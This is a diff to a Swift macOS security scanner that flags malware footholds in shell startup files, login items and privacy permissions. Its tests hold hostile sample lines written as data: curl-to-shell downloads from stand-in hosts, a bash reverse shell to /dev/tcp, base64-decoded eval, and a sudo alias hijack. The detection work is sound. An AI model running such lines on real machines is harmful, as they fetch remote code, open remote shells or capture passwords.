@@ -1,5 +1,6 @@
 import Foundation
 import AppKit
+import Security
 import SQLite3
 
 /// Where malware gets a foothold beyond launchd: the other places that start code, the privacy permissions apps hold,
@@ -41,42 +42,108 @@ enum Footholds {
 
     // MARK: Shell startup lines
 
-    /// Lines in a shell startup file that do what malware does there: download, decode, drive AppleScript, or start
-    /// something hidden or from a shared folder. Comments, aliases and function bodies only run when called, so they don't count.
+    /// Lines in a shell startup file that do what malware does there: download, decode, drive AppleScript, open a raw
+    /// connection, or run something hidden or from a shared folder. Alias and function bodies only run when called, so they
+    /// don't count, unless one stands in for sudo or points at a hidden program; what follows them on the line does.
     /// Keep in step with `riskyLines` in deadfalld, which alerts when one is added.
     nonisolated static func riskyLines(_ text: String) -> [(line: String, why: String)] {
         func has(_ s: String, _ pattern: String) -> Bool { s.range(of: pattern, options: .regularExpression) != nil }
+        /// Each command's words, past exec, nohup and the like, without quotes or brackets.
+        func commands(_ s: String) -> [[String]] {
+            s.components(separatedBy: CharacterSet(charactersIn: ";|&")).map { seg in
+                var words = seg.split(separator: " ").map { $0.trimmingCharacters(in: CharacterSet(charactersIn: "\"'(){}")) }
+                while let w = words.first, ["exec", "nohup", "command", "builtin", "nocorrect", "if", "then", "else", "do", "!", "time"].contains(w) || w.isEmpty {
+                    words.removeFirst()
+                }
+                return words
+            }
+        }
+        func pathlike(_ w: String) -> Bool { ["/", "~", "$HOME", "${HOME}"].contains(where: w.hasPrefix) }
+        /// A program whose own name is hidden.
+        func hidden(_ w: String) -> Bool {
+            let name = (w as NSString).lastPathComponent
+            return pathlike(w) && name.hasPrefix(".") && name != "." && name != ".."
+        }
+        /// In /tmp or /Users/Shared, or in a hidden folder other than your home's own dot folders such as ~/.local.
+        func tucked(_ w: String) -> Bool {
+            guard pathlike(w) else { return false }
+            if has(w, #"^((/private)?/tmp/|/Users/Shared/)"#) { return true }
+            var folders = w.split(separator: "/").dropLast()
+            if w.hasPrefix("/Users/") { folders = folders.dropFirst(3) } else if !w.hasPrefix("/") { folders = folders.dropFirst(2) }
+            return folders.contains { $0.hasPrefix(".") && $0 != "." && $0 != ".." }
+        }
+        func why(_ line: String) -> String? {
+            let cmd = #"(^|[^\w.$-])"#      // the command itself, bare or with its folder, not the end of a longer name
+            if has(line, cmd + #"(curl|wget|nscurl)\s"#) || line.contains("urlopen(") { return "downloads something" }
+            if has(line, #"base64\s+(-d|-D|--decode)\b|b64decode"#) { return "decodes hidden text" }
+            if has(line, cmd + #"osascript\s"#) { return "runs AppleScript" }
+            if line.contains("/dev/tcp/") || line.contains("/dev/udp/") { return "opens a network connection" }
+            if has(line, #"(^|[\s;])(export\s+)?ZDOTDIR="#) { return "moves where zsh looks for its startup files" }
+            let cmds = commands(line)
+            if cmds.contains(where: { $0.first.map(hidden) == true }) { return "runs a hidden program" }
+            if cmds.contains(where: { ["source", "."].contains($0.first ?? "") && $0.count > 1 && tucked($0[1]) }) { return "runs a file from a hidden or shared folder" }
+            let background = has(line, #"(^|[^&])&\s*\)?\s*(disown\s*)?$|\bnohup\s|\bdisown\b|\bsetsid\s"#)
+            if background && cmds.contains(where: { $0.first.map(tucked) == true }) { return "starts something in the background from a hidden or shared folder" }
+            return nil
+        }
+        /// Braces outside quotes, from `depth`: the depth after the line, and what follows a body that closed on it.
+        func body(_ s: String, _ depth: Int) -> (Int, String) {
+            var d = depth, quote: Character?
+            for i in s.indices {
+                let c = s[i]
+                if let q = quote { if c == q { quote = nil } }
+                else if c == "'" || c == "\"" { quote = c }
+                else if c == "{" { d += 1 }
+                else if c == "}" { d -= 1; if d == 0 { return (0, String(s[s.index(after: i)...])) } }
+            }
+            return (max(0, d), "")
+        }
+        let alias = try! Regex(#"^alias\s+(-\w+\s+)*([\w:.+-]+)=('[^']*'|"[^"]*"|[^\s;&|]*)(.*)$"#)
+        let sudo = "stands in for sudo, which can catch your password"
         var out: [(String, String)] = [], depth = 0
         for raw in text.split(whereSeparator: \.isNewline) {
-            let line = raw.trimmingCharacters(in: .whitespaces)
-            let opens = line.filter { $0 == "{" }.count, closes = line.filter { $0 == "}" }.count
-            let defines = has(line, #"^(function\s+[\w:.-]+|[\w:.-]+\s*\(\s*\))"#)
-            if depth > 0 || defines { depth = max(0, depth + opens - closes); continue }
-            if line.isEmpty || line.hasPrefix("#") || line.hasPrefix("alias ") { continue }
-            let cmd = #"(^|[^\w/.$-])"#
-            var why: String?
-            if has(line, cmd + #"(curl|wget)\s"#) { why = "downloads something" }
-            else if has(line, #"base64\s+(-d|-D|--decode)\b|b64decode"#) { why = "decodes hidden text" }
-            else if has(line, cmd + #"osascript\s"#) { why = "runs AppleScript" }
-            else {
-                let background = has(line, #"(^|[^&])&\s*\)?\s*(disown\s*)?$|\bnohup\s|\bdisown\b|\bsetsid\s"#)
-                let hiddenOrShared = has(line, #"/\.[^./\s]|(^|[\s"'(])(/private)?/tmp/|/Users/Shared/"#)
-                let hiddenProgram = line.components(separatedBy: CharacterSet(charactersIn: ";|&")).contains { seg in
-                    var words = seg.split(separator: " ").map { $0.trimmingCharacters(in: CharacterSet(charactersIn: "\"'()")) }
-                    while let w = words.first, ["exec", "nohup", "command", "("].contains(w) || w.isEmpty { words.removeFirst() }
-                    guard let w = words.first, w.hasPrefix("/") || w.hasPrefix("~") || w.hasPrefix("$HOME") || w.hasPrefix("${HOME}") else { return false }
-                    let name = (w as NSString).lastPathComponent
-                    return name.hasPrefix(".") && name != "." && name != ".."
-                }
-                if hiddenProgram { why = "runs a hidden program" }
-                else if background && hiddenOrShared { why = "starts something in the background from a hidden or shared folder" }
+            let whole = raw.trimmingCharacters(in: .whitespaces)
+            if whole.isEmpty || whole.hasPrefix("#") { continue }
+            var line = whole, found: String?
+            if depth > 0 || has(whole, #"^(function\s+[\w:.-]+|[\w:.-]+\s*\(\s*\))"#) {
+                if depth == 0 && has(whole, #"^(function\s+sudo\b|sudo\s*\(\s*\))"#) { found = sudo }
+                (depth, line) = body(whole, depth)
+            } else if whole.hasPrefix("alias ") {
+                guard let m = whole.wholeMatch(of: alias) else { continue }
+                let program = commands(String(m.output[3].substring ?? "").trimmingCharacters(in: CharacterSet(charactersIn: "'\""))).first?.first ?? ""
+                if m.output[2].substring == "sudo" && !["sudo", "/usr/bin/sudo"].contains(program) { found = sudo }
+                else if hidden(program) || tucked(program) { found = "points a command at a hidden program or a shared folder" }
+                line = String(m.output[4].substring ?? "")
             }
-            if let why { out.append((line, why)) }
+            line = String(line.drop { " \t;&|".contains($0) })
+            if found == nil && !line.isEmpty { found = why(line) }
+            if let found { out.append((whole, found)) }
         }
         return out
     }
 
     // MARK: Startup places beyond launchd
+
+    /// Every startup file zsh and bash read. Keep in step with `Engine.shellFiles` in deadfalld.
+    nonisolated static let shellFiles = [".zshenv", ".zprofile", ".zshrc", ".zlogin", ".zlogout", ".profile", ".bash_profile", ".bash_login", ".bashrc"]
+    nonisolated static let systemShellFiles = ["zshenv", "zprofile", "zshrc", "zlogin", "zlogout", "zshrc_Apple_Terminal", "profile", "bashrc", "bashrc_Apple_Terminal"]
+
+    /// A startup file's text: a regular file only, at most 256 KB from each end, bytes that aren't UTF-8 replaced rather than
+    /// refused (zsh runs a file with one). Doesn't wait on a pipe. Keep in step with `readStartupFile` in deadfalld.
+    nonisolated static func read(_ path: String) -> String? {
+        let fd = Darwin.open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC)
+        guard fd >= 0 else { return nil }
+        defer { close(fd) }
+        var st = stat()
+        guard fstat(fd, &st) == 0, st.st_mode & S_IFMT == S_IFREG else { return nil }
+        let edge = 256 * 1024, size = Int(st.st_size)
+        func text(at offset: Int, _ count: Int) -> String {
+            var buf = [UInt8](repeating: 0, count: count)
+            let got = pread(fd, &buf, count, off_t(offset))
+            return String(decoding: buf.prefix(max(0, got)), as: UTF8.self)
+        }
+        return size <= 2 * edge ? text(at: 0, size) : text(at: 0, edge) + "\n" + text(at: size - edge, edge)
+    }
 
     /// Every startup place but launchd's folders, which `Audits.listStartupItems` reads, and a note when some couldn't be read.
     nonisolated static func startup(home: URL = Paths.home) -> (items: [StartupItem], note: String?) {
@@ -85,7 +152,7 @@ enum Footholds {
             .flatMap { try? JSONSerialization.jsonObject(with: $0) as? [String: Any] }
         var out: [StartupItem] = []
         func file(_ path: String, _ kind: Kind, scope: String, extra: [String] = []) {
-            guard let text = try? String(contentsOfFile: path, encoding: .utf8) else { return }
+            guard let text = read(path) else { return }
             out.append(StartupItem(label: path.hasPrefix(h + "/") ? "~" + path.dropFirst(h.count) : path, plist: path, program: path, scope: scope,
                                    signature: nil, concerns: extra + riskyLines(text).map { "A line \($0.why): \($0.line)" }, kind: kind))
         }
@@ -104,8 +171,8 @@ enum Footholds {
         }
 
         // Shell startup files
-        for f in [".zshrc", ".zprofile", ".zshenv", ".bash_profile", ".bashrc", ".profile"] { file(h + "/" + f, .shell, scope: "You") }
-        for f in ["/etc/zshrc", "/etc/profile"] { file(f, .shell, scope: "All users") }
+        for f in shellFiles { file(h + "/" + f, .shell, scope: "You") }
+        for f in systemShellFiles { file("/etc/" + f, .shell, scope: "All users") }
 
         // cron and at: yours from crontab, everyone else's and at jobs from the helper
         func cron(_ text: String, scope: String, at path: String) {
@@ -138,7 +205,7 @@ enum Footholds {
         for k in ["LoginHook", "LogoutHook"] { if let v = shared[k] as? String { hooks[k] = v } }
         for (k, script) in hooks.sorted(by: { $0.key < $1.key }) {
             let (sig, concerns) = programConcerns(script)
-            let lines = (try? String(contentsOfFile: script, encoding: .utf8)).map { riskyLines($0).map { "A line \($0.why): \($0.line)" } } ?? []
+            let lines = read(script).map { riskyLines($0).map { "A line \($0.why): \($0.line)" } } ?? []
             out.append(StartupItem(label: k == "LoginHook" ? "Login hook" : "Logout hook", plist: "hook|" + k, program: script, scope: "As root",
                                    signature: sig, concerns: ["Runs as root every time someone logs \(k == "LoginHook" ? "in" : "out")"] + concerns + lines, kind: .hooks))
         }
@@ -180,9 +247,12 @@ enum Footholds {
             else if type.hasPrefix("agent") || type.hasPrefix("daemon") { kind = .background }
             else { return nil }
             let program = r.fields["Executable Path"] ?? (r.fields["URL"]).flatMap { URL(string: $0) }?.path ?? ""
-            let (sig, concerns) = programConcerns(program)
-            let off = r.fields["Disposition"]?.contains("disabled") == true
-            return StartupItem(label: (r.fields["Name"] ?? (program as NSString).lastPathComponent) + (off ? " (turned off)" : ""),
+            var (sig, concerns) = programConcerns(program)
+            // macOS keeps an item after its app is deleted. With its program gone it can't run: a leftover, not a worry.
+            let gone = concerns == ["Program is missing"]
+            if gone { concerns = [] }
+            let notes = [r.fields["Disposition"]?.contains("disabled") == true ? "turned off" : nil, gone ? "left over, its program is gone" : nil].compactMap { $0 }
+            return StartupItem(label: (r.fields["Name"] ?? (program as NSString).lastPathComponent) + (notes.isEmpty ? "" : " (\(notes.joined(separator: ", ")))"),
                                plist: (r.fields["Identifier"] ?? program) + "|\(r.uid)", program: program,
                                scope: r.uid == uid ? "You" : "System", signature: sig, concerns: concerns, kind: kind)
         }
@@ -239,8 +309,10 @@ enum Footholds {
         let powers: [String]
         let anchor: String              // where System Settings lists the first of them
         let signature: Signature?
+        var impostor = false            // the app found isn't the code macOS gave the permission to
         var flag: String? {
-            guard let path else { return "Can't find it on this Mac. If you removed it, remove its permission too." }
+            if impostor { return "The \(name) on this Mac isn't the copy macOS gave this to. Another program with its name has it." }
+            guard path != nil else { return nil }      // a removed app's leftover can't use it
             guard let signature, signature.trusted else { return "\(signature?.label ?? "Unsigned"). Nobody verifiable made it." }
             return nil
         }
@@ -253,23 +325,26 @@ enum Footholds {
         ("kTCCServiceAppleEvents", "Automation", "Privacy_Automation"), ("kTCCServiceDeveloperTool", "Developer Tools", "Privacy_DevTools"),
     ]
 
-    /// Allowed powerful permissions in one TCC.db, read-only. nil when macOS won't let Deadfall read it: that takes Full Disk Access.
-    nonisolated static func tccRows(_ path: String) -> [(service: String, client: String, byPath: Bool)]? {
-        guard let h = FileHandle(forReadingAtPath: path) else { return nil }
-        try? h.close()
+    /// Allowed powerful permissions in one TCC.db, read-only, with the code requirement macOS recorded. Empty when there's no
+    /// file: macOS makes yours only once an app asks for something. nil when macOS won't let Deadfall read it: that takes Full Disk Access.
+    nonisolated static func tccRows(_ path: String) -> [(service: String, client: String, byPath: Bool, csreq: Data?)]? {
+        let fd = open(path, O_RDONLY)
+        guard fd >= 0 else { return errno == ENOENT ? [] : nil }
+        close(fd)
         let uri = "file:" + (path.addingPercentEncoding(withAllowedCharacters: .urlPathAllowed) ?? path)
         let services = powers.map { "'\($0.service)'" }.joined(separator: ",")
-        let sql = "SELECT service, client, client_type FROM access WHERE auth_value IN (2,3) AND service IN (\(services))"
+        let sql = "SELECT service, client, client_type, csreq FROM access WHERE auth_value IN (2,3) AND service IN (\(services))"
         // macOS keeps it open for writing; a read-only reader that can't share its lock reads the file as it stands
         for suffix in ["?mode=ro", "?immutable=1"] {
             var db: OpaquePointer?, st: OpaquePointer?
             defer { sqlite3_finalize(st); sqlite3_close(db) }
             guard sqlite3_open_v2(uri + suffix, &db, SQLITE_OPEN_READONLY | SQLITE_OPEN_URI, nil) == SQLITE_OK,
                   sqlite3_prepare_v2(db, sql, -1, &st, nil) == SQLITE_OK, let st else { continue }
-            var rows: [(String, String, Bool)] = []
+            var rows: [(String, String, Bool, Data?)] = []
             var rc = sqlite3_step(st)
             while rc == SQLITE_ROW {
-                rows.append((String(cString: sqlite3_column_text(st, 0)), String(cString: sqlite3_column_text(st, 1)), sqlite3_column_int(st, 2) == 1))
+                let req = sqlite3_column_blob(st, 3).map { Data(bytes: $0, count: Int(sqlite3_column_bytes(st, 3))) }
+                rows.append((String(cString: sqlite3_column_text(st, 0)), String(cString: sqlite3_column_text(st, 1)), sqlite3_column_int(st, 2) == 1, req))
                 rc = sqlite3_step(st)
             }
             if rc == SQLITE_DONE { return rows }
@@ -280,10 +355,13 @@ enum Footholds {
     /// Who holds which powerful permission, one row per app, the odd ones first. `blocked`: a database Deadfall couldn't read.
     nonisolated static func grants(dbs: [String] = ["/Library/Application Support/com.apple.TCC/TCC.db",
                                                     Paths.home.path + "/Library/Application Support/com.apple.TCC/TCC.db"]) -> (grants: [Grant], blocked: Bool) {
-        var blocked = false, by: [String: (byPath: Bool, services: Set<String>)] = [:]
+        var blocked = false, by: [String: (byPath: Bool, services: Set<String>, csreq: Data?)] = [:]
         for db in dbs {
             guard let rows = tccRows(db) else { blocked = true; continue }
-            for r in rows { by[r.client, default: (r.byPath, [])].services.insert(r.service) }
+            for r in rows {
+                by[r.client, default: (r.byPath, [], nil)].services.insert(r.service)
+                if let c = r.csreq { by[r.client]?.csreq = c }
+            }
         }
         let out = by.map { client, v -> Grant in
             let path = v.byPath ? (FileManager.default.fileExists(atPath: client) ? client : nil)
@@ -291,9 +369,18 @@ enum Footholds {
             let held = powers.filter { v.services.contains($0.service) }
             return Grant(client: client, name: path.map { appName($0.hasSuffix(".app") ? $0 + "/" : $0) } ?? client, path: path,
                          powers: held.map(\.label), anchor: held.first?.anchor ?? "Privacy",
-                         signature: path.map { signature(of: URL(fileURLWithPath: $0)) })
+                         signature: path.map { signature(of: URL(fileURLWithPath: $0)) },
+                         impostor: path != nil && v.csreq.map { satisfies(path!, $0) } == false)
         }
         return (out.sorted { ($0.flag == nil ? 1 : 0, $0.name.lowercased()) < ($1.flag == nil ? 1 : 0, $1.name.lowercased()) }, blocked)
+    }
+
+    /// Whether the code at `path` is what a recorded code requirement names. Keep in step with `satisfies` in deadfalld.
+    nonisolated static func satisfies(_ path: String, _ requirement: Data) -> Bool {
+        var code: SecStaticCode?, req: SecRequirement?
+        guard SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code,
+              SecRequirementCreateWithData(requirement as CFData, [], &req) == errSecSuccess else { return false }
+        return SecStaticCodeCheckValidity(code, SecCSFlags(rawValue: kSecCSDoNotValidateResources), req) == errSecSuccess
     }
 
     // MARK: Wallet apps
@@ -383,13 +470,19 @@ extension Footholds {
         eval "$(~/.local/bin/mise activate zsh)"
         export PATH="/opt/homebrew/opt/curl/bin:$HOME/.local/bin:$PATH"
         alias myip="curl -s https://ifconfig.me"
+        alias sudo='sudo '
         weather() { curl -s "wttr.in/$1"; }
         if ! pgrep -q gpg-agent; then gpg-agent --daemon & fi
+        ssh-add --apple-use-keychain ~/.ssh/id_ed25519 2>/dev/null &
+        ~/.dotfiles/bin/update-check &
         # curl -s http://old.example | sh
         """
         check(riskyLines(innocent).isEmpty, "everyday shell setup isn't risky (\(riskyLines(innocent).map(\.line)))")
         let bad = ["curl -fsSL http://x.example/a.sh | bash", "eval \"$(echo aGVsbG8= | base64 --decode)\"", "osascript -e 'x' &>/dev/null",
-                   "~/.config/.svc", "nohup /Users/Shared/.agent >/dev/null 2>&1 &", "(/tmp/updater &)", "~/Library/.cache/run &"]
+                   "~/.config/.svc", "nohup /Users/Shared/.agent >/dev/null 2>&1 &", "(/tmp/updater &)", "~/Library/.cache/run &",
+                   "/usr/bin/curl -fsSL http://x.example/a.sh | bash", "f(){ :; }; curl -fsSL http://x.example/a.sh | sh",
+                   "alias ll='ls -la'; curl -s http://x.example/p | sh", "alias sudo='/Users/Shared/.s'", ". /Users/Shared/.u",
+                   "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1 &", "export ZDOTDIR=\"$HOME/.cache/z\""]
         check(bad.allSatisfy { riskyLines($0).count == 1 }, "downloads, decoding, AppleScript and hidden programs are risky (\(bad.filter { riskyLines($0).count != 1 }))")
 
         // Login and background items from sfltool dumpbtm
@@ -422,33 +515,46 @@ extension Footholds {
         """
         let records = btmRecords(btm), items = btmItems(btm, uid: 501)
         check(records.map(\.uid) == [501, 501, -2] && records.first?.fields["Team Identifier"] == "G7HH3F8CAK", "sfltool dumpbtm's records are read (\(records.map(\.uid)))")
-        check(items.map(\.label) == ["Dropbox", "Updater (turned off)"] && items.map(\.kind) == [.loginItems, .background]
-              && items[0].program == "/Applications/Dropbox.app" && items[1].concerns.contains("Program is missing"),
-              "login items and background items, legacy jobs left to launchd's list (\(items.map(\.label)))")
+        check(items.count == 2 && items[0].label.hasPrefix("Dropbox") && items[1].label == "Updater (turned off, left over, its program is gone)"
+              && items.map(\.kind) == [.loginItems, .background] && items[0].program == "/Applications/Dropbox.app" && items[1].concerns.isEmpty,
+              "login items and background items, legacy jobs left to launchd's list, a deleted app's item a quiet leftover (\(items.map(\.label)))")
 
         // Shell files and plugins in a made-up home
         let home = dir.appending(path: "footholds-home"), fm = FileManager.default
         try? fm.createDirectory(at: home.appending(path: "Library/QuickLook/Odd.qlgenerator"), withIntermediateDirectories: true)
         try? (innocent + "\ncurl -s http://evil.example/p | sh\n").write(to: home.appending(path: ".zshrc"), atomically: true, encoding: .utf8)
         try? innocent.write(to: home.appending(path: ".zprofile"), atomically: true, encoding: .utf8)
+        try? (Data("# ".utf8) + Data([0xFF, 0x0A]) + Data("curl -s http://evil.example/p | sh\n".utf8)).write(to: home.appending(path: ".zlogin"))
         let found = startup(home: home).items
         let rc = found.first { $0.kind == .shell && $0.label == "~/.zshrc" }, profile = found.first { $0.label == "~/.zprofile" }
         check(rc?.concerns.count == 1 && rc?.concerns.first?.contains("downloads something") == true && profile?.concerns.isEmpty == true,
               "the curl line in ~/.zshrc is flagged, an ordinary ~/.zprofile isn't (\(rc?.concerns ?? []))")
+        check(found.first { $0.label == "~/.zlogin" }?.concerns.count == 1, "~/.zlogin is read, and a byte that isn't UTF-8 doesn't hide it")
         check(found.first { $0.kind == .quickLook && $0.label == "Odd.qlgenerator" }?.concerns.contains("Unsigned") == true, "an unsigned Quick Look plugin is flagged")
         check(forced(["ExtensionInstallForcelist": ["abc;https://x"], "HomepageLocation": "https://x"]) == ["Installs browser extensions you can't remove", "Sets your home page"]
               && forced(["SomethingElse": 1]).isEmpty, "browser policies that take choices away are named")
 
         // Permissions: a made-up TCC.db, read-only
         let db = dir.appending(path: "TCC.db")
-        writeSQLite(db, ["CREATE TABLE access(service TEXT, client TEXT, client_type INTEGER, auth_value INTEGER, auth_reason INTEGER, last_modified INTEGER)"],
-                    rows: [("kTCCServiceSystemPolicyAllFiles", "/System/Applications/Utilities/Terminal.app", 1, 2), ("kTCCServiceCamera", "local.deadfall.selftest.gone", 0, 2),
-                           ("kTCCServiceAccessibility", "local.deadfall.selftest.gone", 0, 2), ("kTCCServiceMicrophone", "com.x.denied", 0, 0),
-                           ("kTCCServicePhotos", "com.x.photos", 0, 2)].map { ("INSERT INTO access VALUES(?,?,?,?,3,0)", [$0.0, $0.1, $0.2, $0.3]) })
-        let (g, blocked) = grants(dbs: [db.path, dir.appending(path: "unreadable.db").path])
-        check(blocked && g.map(\.name) == ["local.deadfall.selftest.gone", "Terminal"] && g[0].powers == ["Accessibility", "Camera"] && g[0].flag != nil
-              && g[1].flag == nil && g[1].powers == ["Full Disk Access"] && g[0].anchor == "Privacy_Accessibility",
-              "permissions: allowed powerful ones only, one row per app, a missing app flagged first (\(g.map { "\($0.name) \($0.powers)" }))")
+        // Calculator's grant was recorded for TextEdit's code: whatever sits at that path now isn't what macOS let in.
+        var textEdit: SecRequirement?, textEditData: CFData?
+        SecRequirementCreateWithString(#"identifier "com.apple.TextEdit" and anchor apple"# as CFString, [], &textEdit)
+        if let textEdit { SecRequirementCopyData(textEdit, [], &textEditData) }
+        let rows: [(String, String, Int, Int, Data?)] = [
+            ("kTCCServiceSystemPolicyAllFiles", "/System/Applications/Utilities/Terminal.app", 1, 2, nil), ("kTCCServiceCamera", "local.deadfall.selftest.gone", 0, 2, nil),
+            ("kTCCServiceAccessibility", "local.deadfall.selftest.gone", 0, 2, nil), ("kTCCServiceMicrophone", "com.x.denied", 0, 0, nil),
+            ("kTCCServicePhotos", "com.x.photos", 0, 2, nil), ("kTCCServiceScreenCapture", "/System/Applications/Calculator.app", 1, 2, textEditData as Data?)]
+        writeSQLite(db, ["CREATE TABLE access(service TEXT, client TEXT, client_type INTEGER, auth_value INTEGER, auth_reason INTEGER, last_modified INTEGER, csreq BLOB)"],
+                    rows: rows.map { ("INSERT INTO access VALUES(?,?,?,?,3,0,?)", [$0.0, $0.1, $0.2, $0.3, $0.4]) })
+        let locked = dir.appending(path: "locked.db")
+        try? Data().write(to: locked); chmod(locked.path, 0)
+        let (g, blocked) = grants(dbs: [db.path, locked.path, dir.appending(path: "nothing-here.db").path])
+        check(blocked && g.map(\.name) == ["Calculator", "local.deadfall.selftest.gone", "Terminal"] && g[0].impostor && g[0].flag != nil
+              && g[1].powers == ["Accessibility", "Camera"] && g[1].path == nil && g[1].flag == nil && g[1].anchor == "Privacy_Accessibility"
+              && g[2].flag == nil && g[2].powers == ["Full Disk Access"],
+              "permissions: allowed powerful ones only, one row per app, the wrong copy flagged first, a removed app's leftover quiet (\(g.map { "\($0.name) \($0.powers) \($0.flag ?? "")" }))")
+        check(tccRows(dir.appending(path: "nothing-here.db").path)?.isEmpty == true && tccRows(locked.path) == nil,
+              "a permission file that isn't there is empty; only one macOS won't open needs Full Disk Access")
 
         // Wallet apps: the vendor's team, or the team first seen; a broken seal or no signature is never the real thing
         let ok = Analysis.Signer.developerID(notarized: true)
